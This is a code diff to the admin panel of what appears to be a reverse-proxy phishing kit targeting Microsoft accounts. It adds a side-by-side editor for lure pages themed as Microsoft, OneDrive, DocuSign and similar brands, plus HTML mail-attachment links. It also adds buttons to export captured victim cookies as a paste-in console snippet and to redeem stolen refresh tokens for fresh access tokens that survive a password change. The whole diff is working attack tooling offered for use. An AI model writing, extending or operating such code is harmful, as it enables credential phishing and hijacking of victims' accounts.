@@ -641,6 +641,23 @@ code{background:var(--panel-3);border:1px solid var(--line);border-radius:6px;pa
 .modal-wrap{position:fixed;inset:0;z-index:36;display:none;place-items:start center;background:rgba(4,6,11,.6);backdrop-filter:blur(4px);overflow-y:auto;overscroll-behavior:contain;padding:28px 16px 92px}
 .modal-wrap.open{display:grid}
 .modal{width:min(460px,94vw);background:var(--panel);border:1px solid var(--line-2);border-radius:var(--r-lg);box-shadow:var(--shadow-lg);padding:22px;animation:pop .28s cubic-bezier(.22,.61,.36,1);margin:0 auto}
+.modal.wide{width:min(1180px,97vw)}
+/* Editor split: settings on the left, live page on the right, so the page is
+   beside the fields instead of on top of them. */
+.gwgrid{display:grid;grid-template-columns:minmax(320px,1fr) minmax(360px,1.15fr);gap:20px;align-items:start}
+@media(max-width:980px){.gwgrid{grid-template-columns:1fr}}
+.gwleft{min-width:0}
+.gwright{position:sticky;top:0;min-width:0}
+.gwframe{position:relative;background:#fff;border:1px solid var(--line-2);border-radius:var(--r);overflow:hidden;height:min(64vh,620px)}
+.gwframe .pvstage{position:relative;width:100%;height:100%;overflow:hidden;background:#fff}
+.gwframe iframe{position:absolute;left:0;top:0;border:0;background:#fff;transform-origin:top left;box-shadow:0 0 0 1px rgba(0,0,0,.15)}
+.gwframe.picking iframe{pointer-events:auto}
+.gwframe iframe{pointer-events:none}
+.gwframe.dead::after{content:'Page navigated away — press Reload to keep editing';position:absolute;left:0;right:0;bottom:0;padding:7px 10px;font-size:11px;background:#7c2d12;color:#fff;text-align:center}
+.gwpvbar{display:flex;align-items:center;gap:8px;color:var(--text-3);font-size:12px;margin-bottom:8px}
+.gwpvbar .sp{flex:1}
+.pvbtn{border:1px solid var(--line-2);background:var(--panel-2);color:var(--text-2);border-radius:5px;padding:4px 8px;font:inherit;font-size:11px;cursor:pointer}
+.pvbtn.on{background:var(--accent);border-color:var(--accent);color:#fff}
 @keyframes pop{from{opacity:0;transform:scale(.94) translateY(8px)}to{opacity:1;transform:none}}
 .modal h3{margin:0 0 4px;font-size:16px;letter-spacing:-.01em}
 .modal .desc{color:var(--text-3);font-size:13px;margin-bottom:16px}
@@ -1189,6 +1206,7 @@ body{-webkit-tap-highlight-color:transparent}
             '<td class="mono tnum dim">' + g.hits + '</td>' +
             '<td><div class="actions"><a class="btn ghost sm" href="' + escx(g.url) + '" target="_blank" rel="noreferrer">' + ic('external', 13) + '</a>' +
               '<button class="btn ghost sm" data-copy="' + escx(g.url) + '" title="Copy the public link">' + ic('copy', 13) + '</button>' +
+              '<button class="btn ghost sm" data-copy="' + escx(g.url + '/.sable/att') + '" title="Copy the JS-free attachment URL (use it as the mail attachment)">' + ic('download', 13) + '</button>' +
               '<button class="btn sm" data-gw-edit="' + escx(g.id) + '">Edit</button>' +
               '<button class="btn danger sm" data-gw-del="' + escx(g.id) + '" title="Delete gateway">' + ic('trash', 13) + '</button></div></td></tr>';
         }).join('') + '</tbody></table>'
@@ -1438,6 +1456,9 @@ body{-webkit-tap-highlight-color:transparent}
   }
   function renderDrawer(d) {
     var jar = d.latestCookies, cookies = (jar && jar.cookies) || [];
+    var hasRefresh = ((d.sessionArtefacts || []).concat(d.captures || [])).some(function (c) {
+      return /refresh/i.test(String((c && c.name) || ''));
+    });
     var who = d.user || ('Session ' + String(d.id).slice(0, 8));
     $('#drawerTitle').textContent = who;
     $('#drawerSub').textContent = String(d.phishlet || '') + ' · ' + String(d.host || '—') + ' · ' + String(d.ip || '—') + ' · ' + String(d.id).slice(0, 12) + '…' + (d.ready ? ' · READY' : '') + (d.pass ? ' · pw captured' : '') + (d.replayed ? '' : ' · NEW');
@@ -1504,13 +1525,15 @@ body{-webkit-tap-highlight-color:transparent}
       '<a class="btn ghost" href="/api/export/' + escx(d.id) + '?format=cookies.txt"><span class="ic">' + ic('download', 14) + '</span>cookies.txt</a>' +
       '<a class="btn ghost" href="/api/export/' + escx(d.id) + '?format=curl"><span class="ic">' + ic('terminal', 14) + '</span>curl</a>' +
       '<a class="btn ghost" href="/api/export/' + escx(d.id) + '?format=json"><span class="ic">' + ic('braces', 14) + '</span>json</a>' +
+      '<button class="btn ghost" data-jar-js="' + escx(d.id) + '" title="Copy a console snippet that sets these cookies on the real sign-in page - works on any browser, no extension">' + ic('code', 14) + 'Copy cookie JS</button>' +
+      (hasRefresh ? '<button class="btn ghost" data-token="' + escx(d.id) + '" title="Redeem the captured refresh token for a fresh access token (survives a password change)">' + ic('key', 14) + 'Mint token</button>' : '') +
       '<button class="btn ghost" data-clear-cookies="' + escx(d.id) + '" title="Delete the stored cookie jar for this session (the session and creds stay)">' + ic('cookie', 14) + 'Clear cookies</button>' +
       '<button class="btn danger" data-del="' + escx(d.id) + '"><span class="ic">' + ic('trash', 14) + '</span>Delete</button>';
   }
 
   // ---------------------------------------------------------------- modal
-  function modal(html) { $('#modalBox').innerHTML = html; $('#modal').classList.add('open'); }
-  function closeModal() { $('#modal').classList.remove('open'); }
+  function modal(html, wide) { $('#modalBox').innerHTML = html; $('#modal').classList.add('open'); $('#modalBox').classList.toggle('wide', !!wide); }
+  function closeModal() { $('#modal').classList.remove('open'); $('#modalBox').classList.remove('wide'); }
   function mintModal() {
     var NAMES = { microsoft: 'Microsoft - work/school', 'microsoft-personal': 'Personal Microsoft' };
     var opts = (S.phishlets.loaded || []).map(function (p) { return '<option value="' + escx(p.name) + '"' + (p.name === 'microsoft' ? ' selected' : '') + '>' + escx(NAMES[p.name] || p.name) + '</option>'; }).join('');
@@ -1561,17 +1584,28 @@ body{-webkit-tap-highlight-color:transparent}
     let previewTimer = 0;
     let pvMode = 'desk';
     modal('<h3>New gateway</h3><div class="desc">A page on a domain that is <b>not</b> your phish apex. Rotating the apex does not change this host — only where it sends people.</div>' +
+      '<div class="gwgrid"><div class="gwleft">' +
       '<div class="field" style="margin-bottom:12px"><label>name</label><input id="gwName" placeholder="Invoice run A"></div>' +
       '<div class="field" style="margin-bottom:12px"><label>host</label><input id="gwHost" value="' + escx(suggestHost()) + '" placeholder="go.example.com"><div class="tiny dim">Any host, on any domain. Change the label to sit on a different domain.</div></div>' +
       '<div class="field" style="margin-bottom:6px"><label>template</label><select id="gwTpl">' + tplOptions() + '</select></div>' +
-      '<div class="row" style="margin:-2px 0 10px"><button class="btn ghost sm" id="gwTplEdit">Edit HTML</button><button class="btn ghost sm" id="gwTplPreview">Preview</button><span class="tiny dim" style="align-self:center">nothing is created until Create</span></div>' +
+      '<div class="row" style="margin:-2px 0 10px;justify-content:flex-start"><button class="btn ghost sm" id="gwTplEdit">' + ic('code', 13) + 'Advanced: edit HTML</button><span class="tiny dim" style="align-self:center">nothing is created until Create</span></div>' +
       '<div class="field" id="gwHtmlWrap" style="display:none;margin-bottom:12px"><label>page HTML</label><textarea id="gwHtml" rows="12" class="mono" style="width:100%"></textarea></div>' +
-      '<div class="field" id="gwPreviewWrap" style="display:none"><style>#gwPreviewWrap{position:fixed;inset:18px;z-index:2147483000;background:#14161b;border:1px solid #343842;border-radius:10px;box-shadow:0 30px 90px rgba(0,0,0,.55);padding:10px;display:none;flex-direction:column;gap:8px}#gwPreviewWrap .pvbar{display:flex;align-items:center;gap:8px;color:#e9ebf0;font:12px/1.4 system-ui,sans-serif;padding:0 4px}#gwPreviewWrap .pvbar .sp{flex:1}#gwPreviewWrap .pvbtn{border:1px solid #3a3f4a;background:#20242c;color:#cfd4de;border-radius:4px;padding:5px 9px;font:inherit;cursor:pointer}#gwPreviewWrap .pvbtn.on{background:#4b5bd6;border-color:#4b5bd6;color:#fff}#gwPreviewWrap .pvstage{position:relative;flex:1;min-height:0;overflow:hidden;background:#fff;border-radius:6px}#gwPreviewWrap iframe{position:absolute;left:0;top:0;border:0;background:#fff;transform-origin:top left;box-shadow:0 0 0 1px rgba(0,0,0,.15)}</style>' +
-        '<div class="pvbar"><b>Preview</b><span class="dim">placeholder destination · nothing is minted</span><span class="sp"></span><button class="pvbtn on" id="gwPvDesk" type="button">Desktop</button><button class="pvbtn" id="gwPvMob" type="button">Mobile</button><button class="pvbtn" id="gwPvClose" type="button">Close</button></div>' +
-        '<div class="pvstage" id="gwPvStage"><iframe id="gwPreviewFrame" title="Template preview" sandbox="allow-scripts"></iframe></div></div>' +
       '<div class="field" style="margin-bottom:12px"><label>destination</label><select id="gwMode"><option value="auto">auto-mint a fresh lure per visit</option><option value="fixed">fixed URL</option></select></div>' +
       '<div class="field" style="margin-bottom:12px"><label>link lifetime (minutes, for the countdown)</label><input id="gwTtl" type="number" min="1" value="5"></div>' +
-      '<div class="row"><button class="btn ghost" data-close>Cancel</button><button class="btn" id="gwCreate">' + ic('plus', 14) + 'Create</button></div>');
+      '<div class="row" style="gap:10px;margin-bottom:12px;justify-content:flex-start">' +
+        '<div class="field" style="flex:1"><label>gate / cover theme</label><select id="gwTheme"><option value="">neutral (unbranded)</option>' +
+          ['ms-verify', 'ms-access', 'onedrive', 'sharepoint', 'dropbox', 'docusign'].map(function (t) { return '<option value="' + t + '">' + t + '</option>'; }).join('') + '</select></div>' +
+        '<div class="field" style="flex:1"><label>page language</label><select id="gwLocale">' +
+          ['en', 'fr', 'de', 'es', 'it', 'pt', 'ar'].map(function (l) { return '<option value="' + l + '">' + l + '</option>'; }).join('') + '</select></div>' +
+      '</div>' +
+      '<div class="field" style="margin-bottom:12px"><label>attachment name</label><input id="gwFile" placeholder="Invoice-2026.html"><div class="tiny dim">Served by <span class="mono">/.sable/att</span> with no JavaScript, for use as the mail attachment.</div></div>' +
+      '<div class="row" style="margin-top:12px"><button class="btn ghost" data-close>Cancel</button><button class="btn" id="gwCreate">' + ic('plus', 14) + 'Create</button></div>' +
+      '</div><div class="gwright">' +
+      '<div class="gwpvbar"><b>Page</b><span class="sp"></span>' +
+        '<button class="pvbtn on" id="gwPvDesk" type="button">Desktop</button><button class="pvbtn" id="gwPvMob" type="button">Mobile</button><button class="pvbtn" id="gwPvReload" type="button">Reload</button></div>' +
+      '<div class="gwframe picking" id="gwFrame"><div class="pvstage" id="gwPvStage"><iframe id="gwPreviewFrame" title="Page preview" sandbox="allow-scripts allow-same-origin"></iframe></div></div>' +
+      '<div class="tiny dim" style="margin-top:8px">Click any text in the page to edit it in place. Pick a template above to start.</div>' +
+      '</div></div>', true);
     function layoutPreview() {
       const stage = $('#gwPvStage');
       const frame = $('#gwPreviewFrame');
@@ -1586,24 +1620,22 @@ body{-webkit-tap-highlight-color:transparent}
       frame.style.top = '0px';
     }
     window.addEventListener('resize', layoutPreview);
+    // Re-fit while the panel is dragged: the stage changes size, not the window.
+    if (window.ResizeObserver) {
+      try { new ResizeObserver(function () { layoutPreview(); }).observe($('#gwPvStage')); } catch (e) {}
+    }
     $('#gwPvDesk').addEventListener('click', function () {
       pvMode = 'desk'; $('#gwPvDesk').classList.add('on'); $('#gwPvMob').classList.remove('on'); layoutPreview();
     });
     $('#gwPvMob').addEventListener('click', function () {
-      pvMode = 'mob'; $('#gwPvMob').classList.add('on'); $('#gwPvDesk').classList.remove('on'); layoutPreview();
+      pvMode = 'mob'; $('#gwPvMob').classList.add('on'); $('#gwPvDesk').classList.remove('on'); layoutPreview(); renderPreview();
     });
-    $('#gwPvClose').addEventListener('click', function () { $('#gwPreviewWrap').style.display = 'none'; });
-    document.addEventListener('keydown', function (e) {
-      if (e.key === 'Escape' && $('#gwPreviewWrap').style.display !== 'none') {
-        e.preventDefault(); $('#gwPreviewWrap').style.display = 'none';
-      }
-    });
+    $('#gwPvReload').addEventListener('click', function () { renderPreview(); });
     async function renderPreview() {
+      window.__pv = (window.__pv || 0) + 1;
       const html = $('#gwHtml').value || loadedHtml;
-      const wrap = $('#gwPreviewWrap');
-      if (!html) { wrap.style.display = 'none'; return; }
+      if (!html) return;
       const seq = ++previewSeq;
-      wrap.style.display = 'flex';
       layoutPreview();
       try {
         const out = await api('/api/templates/preview', {
@@ -1614,16 +1646,89 @@ body{-webkit-tap-highlight-color:transparent}
         $('#gwPreviewFrame').srcdoc = typeof out === 'string' ? out : '';
         setTimeout(layoutPreview, 0);
       } catch (e) {
-        if (seq === previewSeq) wrap.style.display = 'none';
-        toast('Preview failed', 'bad', e.message);
+        if (seq === previewSeq) toast('Preview failed', 'bad', e.message);
       }
     }
+    // Click-to-edit inside the page, same as the editor modal.
+    function slotForText(text) {
+      const t = String(text || '').replace(/[\\s]+/g, ' ').trim();
+      if (!t) return null;
+      const html = $('#gwHtml').value;
+      const existing = [].slice.call(document.querySelectorAll('[data-gwf]'));
+      for (const i of existing) if (i.getAttribute('placeholder') === t) return i;
+      let plain = '';
+      const map = [];
+      let ws = false;
+      for (let i = 0; i < html.length; i++) {
+        const c = html[i];
+        if (c === '<') {
+          if (/^<(script|style)[\\s>]/i.test(html.slice(i, i + 9))) {
+            const tag = (/^<(script|style)/i).exec(html.slice(i, i + 9))[1].toLowerCase();
+            const end = html.toLowerCase().indexOf('</' + tag, i);
+            if (end !== -1) { const gt = html.indexOf('>', end); i = gt === -1 ? html.length : gt; continue; }
+          }
+          const e = html.indexOf('>', i);
+          i = e === -1 ? html.length : e;
+          continue;
+        }
+        if (c === '&') {
+          const e = html.indexOf(';', i);
+          if (e !== -1 && e - i < 12) { i = e; ws = false; continue; }
+        }
+        if (c === ' ' || c === '\\n' || c === '\\t' || c === '\\r') {
+          if (!ws && plain) { plain += ' '; map.push(i); ws = true; }
+          continue;
+        }
+        plain += c; map.push(i); ws = false;
+      }
+      const at = plain.indexOf(t);
+      if (at === -1) { toast('Could not map that text - use Advanced: edit HTML', 'bad'); return null; }
+      const from = map[at];
+      const to = map[at + t.length - 1] + 1;
+      let n = existing.length + 1;
+      let key = 'w' + n;
+      while (html.indexOf('{{' + key + '|') !== -1) key = 'w' + (++n);
+      $('#gwHtml').value = html.slice(0, from) + '{{' + key + '|' + t + '}}' + html.slice(to);
+      const row = document.createElement('div');
+      row.className = 'field';
+      row.style.marginBottom = '10px';
+      row.innerHTML = '<label>' + escx(key) + '</label><input data-gwf="' + escx(key) + '" value="" placeholder="' + escx(t) + '">';
+      const host = document.querySelector('.gwleft');
+      if (host) host.appendChild(row);
+      const input = row.querySelector('input');
+      renderPreview();
+      input.scrollIntoView({ block: 'nearest' });
+      input.focus();
+      return input;
+    }
+    function wireFrame() {
+      const frame = $('#gwPreviewFrame');
+      if (!frame) return;
+      let doc = null;
+      const attach = () => {
+        try { doc = frame.contentDocument; } catch (e) { doc = null; }
+        $('#gwFrame').classList.toggle('dead', !doc);
+        if (!doc || !doc.body || doc.body.dataset.gwWired) return;
+        doc.body.dataset.gwWired = '1';
+        doc.addEventListener('click', (ev) => {
+          ev.preventDefault();
+          let el = ev.target;
+          while (el && el !== doc.body && !(el.textContent || '').trim()) el = el.parentElement;
+          if (!el || el === doc.body) return;
+          while (el.children.length === 1 && (el.textContent || '').trim().length > 140) el = el.firstElementChild;
+          slotForText(el.textContent);
+        }, true);
+      };
+      attach();
+      frame.addEventListener('load', attach);
+    }
+    setTimeout(wireFrame, 60);
     $('#gwTpl').addEventListener('change', async function () {
       const id = $('#gwTpl').value;
       const seq = ++tplSeq;
       loadedHtml = '';
       $('#gwHtml').value = '';
-      if (!id) { $('#gwPreviewWrap').style.display = 'none'; return; }
+      if (!id) return;
       $('#gwHtmlWrap').style.display = '';
       try {
         const t = await api('/api/template/' + encodeURIComponent(id) + '.json');
@@ -1643,20 +1748,20 @@ body{-webkit-tap-highlight-color:transparent}
       clearTimeout(previewTimer);
       previewTimer = setTimeout(renderPreview, 350);
     });
-    $('#gwTplPreview').addEventListener('click', function () {
-      renderPreview();
-      $('#gwPreviewWrap').scrollIntoView({ block: 'nearest' });
-    });
     $('#gwCreate').addEventListener('click', async function () {
       try {
         const html = $('#gwHtml').value;
+        const vars = {};
+        document.querySelectorAll('[data-gwf]').forEach(function (i) { vars[i.getAttribute('data-gwf')] = i.value; });
         const g = await api('/api/gateways/new', {
           method: 'POST', headers: { 'content-type': 'application/json' },
           body: JSON.stringify({
             name: $('#gwName').value, host: $('#gwHost').value,
             templateId: $('#gwTpl').value || null,
             html: html && html !== loadedHtml ? html : undefined,
-            destMode: $('#gwMode').value, ttlMs: (Number($('#gwTtl').value) || 5) * 60000
+            vars: vars,
+            destMode: $('#gwMode').value, ttlMs: (Number($('#gwTtl').value) || 5) * 60000,
+            theme: $('#gwTheme').value, locale: $('#gwLocale').value, filename: $('#gwFile').value
           })
         });
         const bad = (g.notes || []).filter(function (n) { return /^dns: /.test(n) || /^cert: /.test(n); });
@@ -1670,18 +1775,29 @@ body{-webkit-tap-highlight-color:transparent}
   function gwEditModal(g) {
     modal('<h3>' + escx(g.name) + '</h3><div class="desc">Public link <a href="' + escx(g.url) + '" target="_blank" rel="noreferrer">' + escx(g.url) + '</a></div>' +
       '<div class="tiny dim" style="margin:-4px 0 12px">Rotating the phish apex re-points <b>where this sends people</b> (auto-mint). It never changes this host. To move the link itself to another domain use <b>Move to new domain</b>.</div>' +
-      '<div class="field" style="margin-bottom:12px"><label>name</label><input id="gwEName" value="' + escx(g.name) + '"></div>' +
+      '<div class="gwgrid"><div class="gwleft"><div class="field" style="margin-bottom:12px"><label>name</label><input id="gwEName" value="' + escx(g.name) + '"></div>' +
       '<div class="field" style="margin-bottom:12px"><label>destination</label><select id="gwEMode"><option value="auto"' + (g.destMode === 'fixed' ? '' : ' selected') + '>auto-mint a fresh lure per visit</option><option value="fixed"' + (g.destMode === 'fixed' ? ' selected' : '') + '>fixed URL</option></select></div>' +
       '<div class="field" style="margin-bottom:12px"><label>fixed URL (used when destination = fixed)</label><input id="gwEUrl" value="' + escx(g.destUrl || '') + '" placeholder="https://login.example/?l=..."></div>' +
       '<div class="field" style="margin-bottom:12px"><label>link lifetime (minutes)</label><input id="gwETtl" type="number" min="1" value="' + Math.max(1, Math.round((g.ttlMs || 300000) / 60000)) + '"></div>' +
       '<label class="chk" style="margin-bottom:12px;display:block"><input type="checkbox" id="gwEActive" ' + (g.active ? 'checked' : '') + '> enabled</label>' +
       '<label class="chk" style="margin-bottom:12px;display:block"><input type="checkbox" id="gwEReauth" ' + (g.reauth ? 'checked' : '') + '> "session expired" step before opening</label>' +
+      '<div class="row" style="gap:10px;margin-bottom:12px">' +
+        '<div class="field" style="flex:1"><label>gate / cover theme</label><select id="gwETheme">' +
+          ['', 'ms-verify', 'ms-access', 'onedrive', 'sharepoint', 'dropbox', 'docusign'].map(function (t) {
+            return '<option value="' + t + '"' + ((g.theme || '') === t ? ' selected' : '') + '>' + (t || 'neutral (unbranded)') + '</option>';
+          }).join('') + '</select></div>' +
+        '<div class="field" style="flex:1"><label>page language</label><select id="gwELocale">' +
+          ['', 'en', 'fr', 'de', 'es', 'it', 'pt', 'ar'].map(function (l) {
+            return '<option value="' + l + '"' + ((g.locale || '') === l ? ' selected' : '') + '>' + (l || 'install default') + '</option>';
+          }).join('') + '</select></div>' +
+      '</div>' +
+      '<div class="field" style="margin-bottom:12px"><label>attachment name</label><input id="gwEFile" value="' + escx(g.filename || '') + '" placeholder="Invoice-2026.html"></div>' +
       (function () {
         const fields = g.fields || [];
         const head = '<div class="field" style="margin-bottom:6px"><label>page wording</label></div>';
         if (!fields.length) {
-          return head + '<div class="tiny dim" style="margin-bottom:12px">This page has no editable words yet.' +
-            ' <button class="btn ghost" id="gwAdopt" style="margin-left:6px">Make editable</button></div>';
+          return head + '<div class="tiny dim" style="margin-bottom:12px">No editable wording yet. Click any text in the page on the right to make it editable, or' +
+            ' <button class="btn ghost sm" id="gwAdopt">make every known phrase editable</button></div><div class="gwf"></div>';
         }
         return head + '<div class="gwf">' + fields.map(function (f) {
           const val = (g.vars && g.vars[f.key]) || '';
@@ -1690,12 +1806,18 @@ body{-webkit-tap-highlight-color:transparent}
         }).join('') + '</div>' +
           '<div class="tiny dim" style="margin:-4px 0 12px">Blank restores the page&rsquo;s own wording.</div>';
       })() +
-      '<div class="field" style="margin-bottom:12px"><label>page HTML</label><textarea id="gwEHtml" rows="14" class="mono" style="width:100%">' + escx(g.html) + '</textarea></div>' +
+      '<div class="row" style="margin:0 0 10px;justify-content:flex-start"><button class="btn ghost sm" id="gwEHtmlToggle">' + ic('code', 13) + 'Advanced: edit HTML</button><span class="tiny dim" style="align-self:center">layout only</span></div>' +
+      '<div class="field" id="gwEHtmlWrap" style="display:none;margin-bottom:12px"><label>page HTML</label><textarea id="gwEHtml" rows="14" class="mono" style="width:100%">' + escx(g.html) + '</textarea></div>' +
+      '</div><div class="gwright">' +
+      '<div class="gwpvbar"><b>Page</b><span class="sp"></span>' +
+        '<button class="pvbtn on" id="gwPvDesk" type="button">Desktop</button><button class="pvbtn" id="gwPvMob" type="button">Mobile</button><button class="pvbtn" id="gwPvReload" type="button" title="Re-render the page">Reload</button></div>' +
+      '<div class="gwframe picking" id="gwFrame"><div class="pvstage" id="gwPvStage"><iframe id="gwPreviewFrame" title="Page preview" sandbox="allow-scripts allow-same-origin"></iframe></div></div>' +
+      '<div class="tiny dim" style="margin-top:8px">Click any text in the page to edit it in place.</div>' +
+      '</div></div>' +
       '<div class="row" style="flex-wrap:wrap"><button class="btn ghost" data-close>Cancel</button>' +
-        '<button class="btn ghost" id="gwPreview">Preview</button>' +
         '<button class="btn ghost" id="gwMoveBtn">' + ic('globe', 14) + 'Move to new domain</button>' +
         '<button class="btn danger" id="gwDelBtn">' + ic('trash', 14) + '</button>' +
-        '<button class="btn" id="gwSave">Save</button></div>');
+        '<button class="btn" id="gwSave">Save</button></div>', true);
     function gwDraft() {
       const vars = {};
       document.querySelectorAll('[data-gwf]').forEach(function (i) { vars[i.getAttribute('data-gwf')] = i.value; });
@@ -1711,7 +1833,155 @@ body{-webkit-tap-highlight-color:transparent}
         if (fresh) gwEditModal(fresh);
       } catch (e) { toast('Adopt failed', 'bad', e.message); }
     });
-    $('#gwPreview').addEventListener('click', async function () {
+    $('#gwEHtmlToggle').addEventListener('click', function () {
+      const w = $('#gwEHtmlWrap');
+      w.style.display = w.style.display === 'none' ? '' : 'none';
+      if (w.style.display !== 'none') $('#gwEHtml').focus();
+    });
+    // ---- inline page preview (right column)
+    let pvMode = 'desk';
+    let pvSeq = 0;
+    function layoutFrame() {
+      const stage = $('#gwPvStage');
+      const frame = $('#gwPreviewFrame');
+      if (!stage || !frame) return;
+      const W = pvMode === 'mob' ? 390 : 1280;
+      const H = pvMode === 'mob' ? 844 : 900;
+      const s = Math.min(1, stage.clientWidth / W, stage.clientHeight / H);
+      frame.style.width = W + 'px';
+      frame.style.height = H + 'px';
+      frame.style.transform = 'scale(' + s + ')';
+      frame.style.left = Math.max(0, (stage.clientWidth - W * s) / 2) + 'px';
+      frame.style.top = '0px';
+    }
+    async function renderPreview() {
+      const seq = ++pvSeq;
+      try {
+        const html = await api('/api/gateway/preview/' + encodeURIComponent(g.id), {
+          method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify(gwDraft())
+        });
+        if (seq !== pvSeq) return;
+        $('#gwPreviewFrame').srcdoc = typeof html === 'string' ? html : '';
+        setTimeout(layoutFrame, 0);
+      } catch (e) { /* keep the last good page */ }
+    }
+    $('#gwPvDesk').addEventListener('click', function () {
+      pvMode = 'desk'; $('#gwPvDesk').classList.add('on'); $('#gwPvMob').classList.remove('on'); layoutFrame(); renderPreview();
+    });
+    $('#gwPvMob').addEventListener('click', function () {
+      pvMode = 'mob'; $('#gwPvMob').classList.add('on'); $('#gwPvDesk').classList.remove('on'); layoutFrame(); renderPreview();
+    });
+    $('#gwPvReload').addEventListener('click', function () { renderPreview(); });
+    window.addEventListener('resize', layoutFrame);
+    if (window.ResizeObserver) {
+      try { new ResizeObserver(function () { layoutFrame(); }).observe($('#gwPvStage')); } catch (e) {}
+    }
+    // Click a piece of text in the page -> it becomes an inline editable slot.
+    // A slot already containing that text is focused instead of duplicated.
+    function slotForText(text) {
+      const t = String(text || '').replace(/[\\s]+/g, ' ').trim();
+      if (!t) return null;
+      const html = $('#gwEHtml').value;
+      const inputs = [].slice.call(document.querySelectorAll('[data-gwf]'));
+      for (const i of inputs) {
+        const key = i.getAttribute('data-gwf');
+        const val = i.value.trim();
+        if (val && val === t) return i;
+        if (!val && (i.getAttribute('placeholder') || '').trim() === t) return i;
+      }
+      // The rendered text is rarely a literal slice of the source: markup and
+      // entities sit inside it ("Balance <b>due</b>", "A &amp; B"). Flatten the
+      // HTML to plain text while keeping a map back to source offsets, find the
+      // phrase there, and replace the whole span so it stays one editable unit.
+      // No regex: this bundle is a template literal, where backslashes collapse.
+      let plain = '';
+      const map = [];
+      let ws = false;
+      let skip = 0;
+      for (let i = 0; i < html.length; i++) {
+        const c = html[i];
+        if (c === '<') {
+          // Track <script>/<style> so their contents are not treated as wording.
+          if (/^<(script|style)[\\s>]/i.test(html.slice(i, i + 9))) {
+            const tag = (/^<(script|style)/i).exec(html.slice(i, i + 9))[1].toLowerCase();
+            const end = html.toLowerCase().indexOf('</' + tag, i);
+            if (end !== -1) { const gt = html.indexOf('>', end); i = gt === -1 ? html.length : gt; continue; }
+          }
+          const e = html.indexOf('>', i);
+          i = e === -1 ? html.length : e;
+          continue;
+        }
+        if (c === '&') {
+          const e = html.indexOf(';', i);
+          if (e !== -1 && e - i < 12) { i = e; ws = false; continue; }
+        }
+        if (c === ' ' || c === '\\n' || c === '\\t' || c === '\\r') {
+          if (!ws && plain) { plain += ' '; map.push(i); ws = true; }
+          continue;
+        }
+        plain += c;
+        map.push(i);
+        ws = false;
+      }
+      const at = plain.indexOf(t);
+      window.__lastClick = t;
+      if (at === -1) {
+        window.__plainHead = plain.slice(0, 160);
+        window.__htmlHead = html.slice(0, 160);
+        toast('Could not map that text - use Advanced: edit HTML', 'bad');
+        return null;
+      }
+      const from = map[at];
+      const to = map[at + t.length - 1] + 1;
+      let n = inputs.length + 1;
+      let key = 'w' + n;
+      while (html.indexOf('{{' + key + '|') !== -1) key = 'w' + (++n);
+      $('#gwEHtml').value = html.slice(0, from) + '{{' + key + '|' + t + '}}' + html.slice(to);
+      const wrap = document.querySelector('.gwf');
+      const row = document.createElement('div');
+      row.className = 'field';
+      row.style.marginBottom = '10px';
+      row.innerHTML = '<label>' + escx(key) + '</label><input data-gwf="' + escx(key) + '" value="" placeholder="' + escx(t) + '">';
+      if (wrap) wrap.appendChild(row);
+      else {
+        const host = document.querySelector('.gwleft');
+        if (host) host.appendChild(row);
+      }
+      const input = row.querySelector('input');
+      renderPreview();
+      input.scrollIntoView({ block: 'nearest' });
+      input.focus();
+      return input;
+    }
+    function wireFrame() {
+      const frame = $('#gwPreviewFrame');
+      if (!frame) return;
+      let doc = null;
+      const attach = () => {
+        try { doc = frame.contentDocument; } catch (e) { doc = null; }
+        // A refresh, or a decoy whose own timer redirected it, leaves us without
+        // a same-origin document: mark the frame and let the click path re-render.
+        $('#gwFrame').classList.toggle('dead', !doc);
+        if (!doc || !doc.body || doc.body.dataset.gwWired) return;
+        doc.body.dataset.gwWired = '1';
+        doc.addEventListener('click', (ev) => {
+          ev.preventDefault();
+          let el = ev.target;
+          while (el && el !== doc.body && !(el.textContent || '').trim()) el = el.parentElement;
+          if (!el || el === doc.body) return;
+          // Descend while the block is still much longer than a phrase, so a click
+          // on a wrapped card never yields the whole page as "the text".
+          while (el.children.length === 1 && (el.textContent || '').trim().length > 140) el = el.firstElementChild;
+          slotForText(el.textContent);
+          window.__lastOuter = (el.outerHTML || '').slice(0, 220);
+          window.__codes = [].slice.call(String(el.textContent || '')).slice(0, 40).map(function (c) { return c.charCodeAt(0); }).join(',');
+        }, true);
+      };
+      attach();
+      frame.addEventListener('load', attach);
+    }
+    const pvBtn = $('#gwPreview');
+    if (pvBtn) pvBtn.addEventListener('click', async function () {
       const d = gwDraft();
       const w = window.open('', '_blank');
       try {
@@ -1721,6 +1991,8 @@ body{-webkit-tap-highlight-color:transparent}
         if (w) { w.document.write(typeof html === 'string' ? html : JSON.stringify(html)); w.document.close(); }
       } catch (e) { if (w) w.close(); toast('Preview failed', 'bad', e.message); }
     });
+    setTimeout(wireFrame, 60);
+    setTimeout(function () { renderPreview(); }, 80);
     $('#gwSave').addEventListener('click', async function () {
       try {
         const d = gwDraft();
@@ -1729,6 +2001,7 @@ body{-webkit-tap-highlight-color:transparent}
           body: JSON.stringify({
             name: $('#gwEName').value, html: d.html, vars: d.vars, destMode: $('#gwEMode').value,
             destUrl: $('#gwEUrl').value, ttlMs: (Number($('#gwETtl').value) || 5) * 60000,
+            theme: $('#gwETheme').value, locale: $('#gwELocale').value, filename: $('#gwEFile').value,
             active: $('#gwEActive').checked, reauth: $('#gwEReauth').checked
           })
         });
@@ -1797,6 +2070,21 @@ body{-webkit-tap-highlight-color:transparent}
   }
 
   // ---------------------------------------------------------------- live
+  async function copyJarJs(id) {
+    try {
+      var r = await api('/api/session/' + encodeURIComponent(id) + '/jar.js', { method: 'POST' });
+      await navigator.clipboard.writeText(r.content);
+      toast('Cookie JS copied', 'ok', r.cookieCount + ' cookie(s) — paste on the sign-in page console, then reload');
+    } catch (e) { toast('Copy failed', 'bad', e.message); }
+  }
+  async function mintToken(id) {
+    try {
+      var r = await api('/api/session/' + encodeURIComponent(id) + '/refresh-token', { method: 'POST' });
+      await navigator.clipboard.writeText(r.accessToken);
+      toast('Access token minted', 'ok', 'tenant ' + r.tenant + ' · expires in ' + Math.round((r.expiresIn || 0) / 60) + ' min — copied');
+      lastSig = ''; render(true);
+    } catch (e) { toast('Token exchange failed', 'bad', e.message); }
+  }
   async function openLive(id) {
     try {
       var r = await api('/api/live/' + encodeURIComponent(id), { method: 'POST' });
@@ -1928,6 +2216,8 @@ body{-webkit-tap-highlight-color:transparent}
